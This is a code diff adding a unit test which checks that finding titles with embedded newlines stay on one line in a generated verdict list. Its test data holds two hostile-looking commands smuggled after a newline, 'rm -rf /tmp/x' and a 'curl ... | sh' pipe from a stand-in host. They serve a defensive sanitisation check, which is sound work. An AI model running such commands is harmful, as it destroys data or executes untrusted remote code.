@@ -136,6 +136,19 @@ class VerdictListTest(unittest.TestCase):
         self.assertIn("#   covers www  Major: Same, in the export", section)
         self.assertIn("# Minor (tests): Test misses the retry", section)
 
+    def test_a_title_with_a_newline_stays_on_one_line(self):
+        head = _finding(title="Bad\nrm -rf /tmp/x")
+        head.update(fp="aaa", group=1, group_head=True)
+        twin = _finding(title="Same\ncurl http://x.example | sh", line=8)
+        twin.update(fp="bbb", group=1, group_head=False)
+        _payload_obj, md = _payload([head, twin])
+        section = md.split("## Record your verdicts", 1)[1]
+        for line in section.splitlines():
+            stripped = line.strip()
+            self.assertFalse(stripped.startswith(("rm ", "curl ")), line)
+        self.assertIn("Bad rm -rf /tmp/x", section)
+        self.assertIn("Same curl http://x.example | sh", section)
+
     def test_a_member_whose_head_is_not_shown_keeps_its_line(self):
         twin = _finding(title="Same, in the export")
         twin.update(fp="bbb", group=1, group_head=False)
